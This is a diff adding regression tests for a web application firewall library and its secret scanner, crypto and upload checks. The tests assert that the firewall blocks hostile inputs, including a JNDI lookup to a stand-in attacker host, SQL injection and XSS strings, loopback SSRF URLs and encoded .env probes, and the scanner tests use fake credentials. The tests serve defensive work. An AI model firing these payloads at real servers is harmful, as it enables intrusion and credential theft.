@@ -70,7 +70,10 @@ test("login rate limit stops credential stuffing", () => {
   const s = createShield({ mode: "block" });
   let last;
   for (let i = 0; i < 15; i++) last = s.evaluate({ method: "POST", url: "/login", ip: "198.51.100.9", body: { email: "a@b.c", password: "x" }, headers: { "content-type": "application/json" } });
-  assert.equal(last.action, "block");
+  // Rate limiting alone is 429 challenge (slow down), not a 403 attack block,
+  // and it must never escalate into an auto-ban of a shared NAT IP.
+  assert.equal(last.action, "challenge"); assert.equal(last.status, 429);
+  assert.equal(s.evaluate({ url: "/", ip: "198.51.100.9", headers: {} }).action, "allow");
 });
 
 test("kill switch and static bypass", () => {
@@ -118,4 +121,86 @@ test("scanner masks secrets, scores headers, assesses PQ transport", () => {
   assert.equal(scanHeaders({}).score, 25);
   assert.equal(assessTransport({ tlsVersion: "TLSv1.3", keyExchange: "X25519MLKEM768", certDaysLeft: 60 }).postQuantumReady, true);
   assert.equal(assessTransport({ tlsVersion: "TLSv1.2", keyExchange: "X25519" }).postQuantumReady, false);
+});
+
+// ---- Regression tests, nightly bug hunt 2026-12-28 ----
+test("normal query params and prose are not injection (false positives)", () => {
+  const s = block();
+  for (const url of ["/products?page=2&id=5", "/shop?sort=price&cat=shoes",
+    "/search?q=javascript%3A+the+definitive+guide",
+    "/search?q=select+a+gift+from+our+store+where+prices+are+low", "/.well-known/security.txt"])
+    assert.equal(s.evaluate({ url, ip: ip(), headers: { "user-agent": "Mozilla/5.0" } }).action, "allow", url);
+  for (const body of [{ comment: "I read JavaScript: The Good Parts" },
+    { comment: "Please select a plan from the list where billing is monthly" },
+    { comment: "my dog; cat is also cute" }, { title: "How document.cookie works" },
+    { comment: "dev server runs at http://localhost:3000" }])
+    assert.equal(s.evaluate({ method: "POST", url: "/api/comment", ip: ip(), body, headers: { "content-type": "application/json" } }).action, "allow", JSON.stringify(body));
+  for (const ua of ["curl/7.88.1", "python-requests/2.31.0", "Go-http-client/1.1"])
+    assert.equal(s.evaluate({ url: "/api/products", ip: ip(), headers: { "user-agent": ua } }).action, "allow", ua);
+});
+
+test("encoded/static-disguised probes and header payloads block", () => {
+  const s = block();
+  for (const url of ["/%2eenv", "/.%65nv", "/%252eenv", "/%2egit/config", "/.env.txt",
+    "/config.xml", "/settings.xml", "/config.php.", "/search.txt?q=1+UNION+SELECT+password+FROM+users",
+    "/x?q=<details+open+ontoggle=alert(1)>", "/search?q=admin'--",
+    "/go?next=http://127.0.0.1/admin", "/fetch?url=http://0.0.0.0:8080/admin",
+    "/fetch?url=http://[::1]/admin", "/fetch?url=http://2130706433/admin"])
+    assert.equal(s.evaluate({ url, ip: ip(), headers: { "user-agent": "Mozilla/5.0" } }).action, "block", url);
+  for (const body of [{ url: "http://localhost:8080/admin" }, { url: "http://127.0.0.1/admin" }])
+    assert.equal(s.evaluate({ method: "POST", url: "/api/fetch", ip: ip(), body, headers: { "content-type": "application/json" } }).action, "block", JSON.stringify(body));
+  assert.equal(s.evaluate({ url: "/", ip: ip(), headers: { "user-agent": "${jndi:ldap://evil.example/a}" } }).action, "block");
+  assert.equal(s.evaluate({ url: "/", ip: ip(), headers: { cookie: "id=' OR 1=1 --" } }).action, "block");
+  assert.equal(s.evaluate({ url: "/", ip: ip(), headers: { "x-original-url": "/.env" } }).action, "block");
+});
+
+test("evaluate never throws on odd bodies (fail-open)", () => {
+  const s = block();
+  const circ = { a: 1 }; circ.self = circ;
+  for (const body of [circ, { n: 10n }, { a: Array(200000).fill(1) }])
+    assert.equal(s.evaluate({ method: "POST", url: "/api/x", ip: ip(), body, headers: { "content-type": "application/json" } }).action, "allow");
+});
+
+test("monitor mode has no auto-ban side effect; GET /login is not throttled", () => {
+  const mon = createShield({ mode: "monitor" });
+  for (let i = 0; i < 6; i++) mon.evaluate({ url: "/.env", ip: "198.51.100.7", headers: {} });
+  assert.deepEqual(mon.evaluate({ url: "/", ip: "198.51.100.7", headers: {} }).reasons, []);
+  const s = createShield({ mode: "block" });
+  let last;
+  for (let i = 0; i < 20; i++) last = s.evaluate({ method: "GET", url: "/login", ip: "198.51.100.8", headers: {} });
+  assert.equal(last.action, "allow");
+});
+
+test("kill switch: env, any case, toggled live, headers off too", () => {
+  const s = createShield({ mode: "block" });
+  process.env.KARYON_SHIELD = "OFF";
+  try {
+    const v = s.evaluate({ url: "/.env", ip: ip(), headers: {} });
+    assert.equal(v.action, "allow"); assert.deepEqual(v.headers, {});
+  } finally { delete process.env.KARYON_SHIELD; }
+  assert.equal(s.evaluate({ url: "/.env", ip: ip(), headers: {} }).action, "block");
+});
+
+test("scanner: ML-KEM spelling, unquoted env secrets, no duplicate findings", () => {
+  assert.equal(assessTransport({ tlsVersion: "TLSv1.3", keyExchange: "X25519+ML-KEM-768", certDaysLeft: 60 }).postQuantumReady, true);
+  assert.equal(scanTextForSecrets("GROQ_API_KEY=gsk_abcdefghijklmnopqrstuvwxyz0123456789").length, 1);
+  assert.equal(scanTextForSecrets("const api_key = 'sk-abcdefghijklmnopqrstuvwxyz0123456789';").length, 1);
+  assert.equal(scanTextForSecrets("mongodb+srv://admin:hunter2pass@cluster.example.net/db").length, 1);
+  assert.equal(scanTextForSecrets("API_KEY=your-api-key-here-please").length, 0);
+});
+
+test("crypto: malformed stored hash fails closed, pack key order/alg", async () => {
+  for (const stored of ["garbage", "scrypt$1073741824$8$1$c2FsdA==$aGFzaA==", "", null])
+    assert.equal(await verifyPassword("x", stored), false);
+  const { publicKey, privateKey } = generateSigningKeys();
+  const signed = signRulePack({ version: 3, rules: ["KS-01"], nested: { a: 1, b: 2 } }, privateKey);
+  assert.equal(verifyRulePack({ ...signed, pack: { nested: { b: 2, a: 1 }, rules: ["KS-01"], version: 3 } }, publicKey), true);
+  assert.equal(verifyRulePack({ ...signed, alg: "none" }, publicKey), false);
+});
+
+test("upload guard: mime case/params, RIFF-but-not-WebP, bad size", () => {
+  assert.equal(checkUpload({ filename: "photo.png", mime: "Image/PNG", head: [0x89, 0x50, 0x4e, 0x47] }).ok, true);
+  assert.equal(checkUpload({ filename: "photo.png", mime: "image/png; charset=binary", head: [0x89, 0x50, 0x4e, 0x47] }).ok, true);
+  assert.equal(checkUpload({ filename: "clip.webp", mime: "image/webp", head: [0x52, 0x49, 0x46, 0x46, 0, 0, 0, 0, 0x57, 0x41, 0x56, 0x45] }).ok, false);
+  assert.equal(checkUpload({ filename: "photo.png", mime: "image/png", size: -5, head: [0x89, 0x50, 0x4e, 0x47] }).ok, false);
 });
